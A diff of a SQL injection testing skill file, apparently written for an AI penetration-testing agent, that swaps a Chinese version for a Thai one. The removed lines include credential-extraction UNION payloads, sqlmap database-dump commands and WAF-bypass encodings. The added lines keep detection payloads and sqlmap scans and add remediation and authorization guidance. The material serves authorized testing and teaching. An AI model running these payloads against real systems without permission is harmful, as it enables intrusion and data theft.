@@ -1,102 +1,60 @@
 ---
 name: sql-injection-testing
-description: SQL注入测试的专业技能和方法论
+description: ระเบียบวิธีและทักษะเฉพาะทางสำหรับการทดสอบช่องโหว่ SQL Injection (Error-Based, Boolean-Blind, Time-Based, Union-Based) และแนวทางป้องกัน
 version: 1.0.0
 ---
 
-# SQL注入测试技能
+# การทดสอบช่องโหว่ SQL Injection
 
-## 概述
+## ภาพรวม
 
-SQL注入是一种常见且危险的Web应用漏洞。本技能提供了系统化的SQL注入测试方法、检测技术和利用策略。
+SQL Injection คือช่องโหว่ที่เกิดขึ้นเมื่อแอปพลิเคชันนำข้อมูลจากผู้ใช้งานมาต่อข้อความเข้ากับคำสั่ง SQL โดยตรงโดยไม่ใช้ Parameterized Query ทักษะนี้ครอบคลุมขั้นตอนการตรวจจับ การยืนยันผลอย่างปลอดภัย และมาตรการแก้ไข
 
-## 测试方法
+## วิธีการทดสอบ
 
-### 1. 参数识别
-- 识别所有用户输入点：URL参数、POST数据、HTTP头、Cookie等
-- 重点关注：id、search、filter、sort等参数
-- 使用Burp Suite或类似工具拦截和修改请求
+### 1. ระบุจุดรับข้อมูล (Input Vectors)
+ตรวจสอบทุกพารามิเตอร์ที่ส่งเข้าเซิร์ฟเวอร์ ได้แก่ URL Query, POST Body, JSON/XML Payload, HTTP Headers และ Cookie โดยเฉพาะพารามิเตอร์อย่าง `id`, `search`, `filter`, `sort`, `order`
 
-### 2. 基础检测
-- 单引号测试：`'` - 查看是否出现SQL错误
-- 布尔盲注：`' AND '1'='1` vs `' AND '1'='2`
-- 时间盲注：`' AND SLEEP(5)--`
-- 联合查询：`' UNION SELECT NULL--`
+### 2. การตรวจจับพื้นฐาน
+- **Syntax / Error-Based**: ทดสอบอักขระ `'` หรือ `"` เพื่อสังเกตข้อความ Error จากฐานข้อมูล
+- **Boolean-Based Blind**: เปรียบเทียบผลตอบกลับระหว่างเงื่อนไขจริงและเท็จ เช่น `' AND '1'='1` เทียบกับ `' AND '1'='2`
+- **Time-Based Blind**: ตรวจสอบระยะเวลาตอบกลับที่แตกต่างอย่างมีนัยสำคัญ เช่น `' AND SLEEP(5)--` (MySQL) หรือ `pg_sleep(5)` (PostgreSQL)
+- **Union-Based**: ทดสอบจำนวนคอลัมน์ด้วย `ORDER BY` หรือ `' UNION SELECT NULL--`
 
-### 3. 数据库识别
-- MySQL：`' AND @@version LIKE '%mysql%'--`
-- PostgreSQL：`' AND version() LIKE '%PostgreSQL%'--`
-- MSSQL：`' AND @@version LIKE '%Microsoft%'--`
-- Oracle：`' AND (SELECT banner FROM v$version WHERE rownum=1) LIKE '%Oracle%'--`
+### 3. การระบุชนิดฐานข้อมูล (DBMS Fingerprinting)
+ตรวจสอบความแตกต่างของฟังก์ชันเวอร์ชัน เช่น `@@version` (MySQL/MSSQL), `version()` (PostgreSQL) และ `v$version` (Oracle)
 
-### 4. 信息提取
-- 数据库名：`' UNION SELECT database()--`
-- 表名：`' UNION SELECT table_name FROM information_schema.tables--`
-- 列名：`' UNION SELECT column_name FROM information_schema.columns WHERE table_name='users'--`
-- 数据提取：`' UNION SELECT username,password FROM users--`
-
-## 工具使用
+## เครื่องมือที่ใช้งาน
 
 ### sqlmap
 ```bash
-# 基础扫描
-sqlmap -u "http://target.com/page?id=1"
+# ตรวจสอบพารามิเตอร์ GET
+sqlmap -u "http://target.com/page?id=1" --batch
 
-# 指定参数
-sqlmap -u "http://target.com/page" --data="id=1" --method=POST
+# ตรวจสอบพารามิเตอร์ POST
+sqlmap -u "http://target.com/page" --data="id=1" --method=POST --batch
 
-# 指定数据库类型
-sqlmap -u "http://target.com/page?id=1" --dbms=mysql
-
-# 获取数据库列表
-sqlmap -u "http://target.com/page?id=1" --dbs
-
-# 获取表
-sqlmap -u "http://target.com/page?id=1" -D database_name --tables
-
-# 获取数据
-sqlmap -u "http://target.com/page?id=1" -D database_name -T users --dump
+# ระบุชนิด DBMS เพื่อลดทราฟฟิกที่ไม่จำเป็น
+sqlmap -u "http://target.com/page?id=1" --dbms=mysql --current-db --batch
 ```
 
-### 手动测试
-- 使用Burp Suite的Repeater模块
-- 使用浏览器开发者工具
-- 编写Python脚本自动化测试
+### การทดสอบด้วยมือ
+ใช้ Burp Suite Repeater ประกอบการตรวจสอบความแข็งแรงของตัวกรอง (เช่น การเข้ารหัส URL, คอมเมนต์ `/**/`, และการเว้นวรรค)
 
-## 绕过技术
+## การยืนยันผลและบันทึกหลักฐาน
 
-### WAF绕过
-- 编码绕过：URL编码、Unicode编码、十六进制编码
-- 注释绕过：`/**/`, `--`, `#`
-- 大小写混合：`SeLeCt`, `UnIoN`
-- 空格替换：`/**/`, `+`, `%09`(Tab), `%0A`(换行)
+1. ยืนยันด้วยหลักฐานที่ทำซ้ำได้จริง (เช่น ผลต่าง Boolean/Time-Based หรือชื่อฐานข้อมูล/เวอร์ชันแบบอ่านอย่างเดียว)
+2. ประเมินผลกระทบต่อความลับและความถูกต้องของข้อมูล
+3. บันทึก Request/Response และ PoC ผ่านเครื่องมือ `report_finding`
 
-### 示例
-```
-原始：' UNION SELECT NULL--
-绕过1：'/**/UNION/**/SELECT/**/NULL--
-绕过2：'%55nion%20select%20null--
-绕过3：'/*!UNION*//*!SELECT*/null--
-```
+## แนวทางป้องกันและแก้ไข
 
-## 验证和报告
+1. **ใช้ Parameterized Query / Prepared Statement ทุกคำสั่ง SQL** และหลีกเลี่ยงการต่อ String
+2. **ใช้ ORM อย่างปลอดภัย** (ระวังเมธอด raw query)
+3. **ตรวจสอบ Input ด้วย Allowlist** สำหรับส่วนที่ไม่สามารถทำ Parameterize ได้ เช่น ชื่อคอลัมน์ในการ `ORDER BY`
+4. **ยึดหลัก Least Privilege** สำหรับบัญชีเชื่อมต่อฐานข้อมูล และปิดการแสดง Database Error ต่อผู้ใช้งาน
 
-### 验证步骤
-1. 确认可以执行SQL语句
-2. 提取数据库信息验证
-3. 评估影响范围（数据泄露、权限提升等）
-4. 记录完整的POC（请求/响应）
-5. 通过 `report_finding` 工具将确认的漏洞录入平台（本平台记录漏洞的唯一入口），字段涵盖位置、类型、严重度、复现步骤/PoC 与修复建议
+## ข้อควรระวัง
 
-### 报告要点
-- 漏洞位置和参数
-- 影响的数据和系统
-- 完整的利用步骤
-- 修复建议（参数化查询、输入验证等）
-
-## 注意事项
-
-- 仅在授权测试环境中进行
-- 避免对生产数据造成破坏
-- 谨慎使用DROP、DELETE等危险操作
-- 记录所有测试步骤以便复现
+- ดำเนินการเฉพาะในขอบเขตที่ได้รับอนุญาตเป็นลายลักษณ์อักษรเท่านั้น
+- ห้ามใช้คำสั่งที่แก้ไขหรือทำลายข้อมูล เช่น `DROP`, `DELETE`, `UPDATE` ในการทดสอบ
